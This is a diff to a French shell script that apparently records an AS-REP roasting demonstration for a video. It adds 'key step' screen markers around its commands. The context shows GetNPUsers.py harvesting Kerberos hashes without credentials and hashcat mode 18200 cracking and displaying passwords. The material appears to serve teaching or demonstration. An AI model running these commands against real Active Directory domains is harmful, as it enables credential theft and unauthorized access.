@@ -70,6 +70,7 @@ HASHES="$DOSSIER_PREUVES/asrep.hash"
 
 # -no-pass : on n'envoie AUCUN mot de passe. C'est tout l'interet.
 # -format hashcat : produit directement la forme $krb5asrep$23$ attendue.
+ECRAN_CLE=1   # etape cle de la video : les hachages obtenus sans aucun identifiant
 trace '01-getnpusers' \
     GetNPUsers.py "$DOMAINE_FQDN/" \
         -usersfile "$LISTE" \
@@ -148,6 +149,7 @@ trace '02-hashcat-dictionnaire' \
         --force --potfile-path "$POTFILE"
 
 ECRAN_FILTRE=filtre_motdepasse
+ECRAN_CLE=1   # etape cle de la video : les mots de passe casses
 trace '03-hashcat-resultats' \
     hashcat -m 18200 "$HASHES" --show --potfile-path "$POTFILE"
 
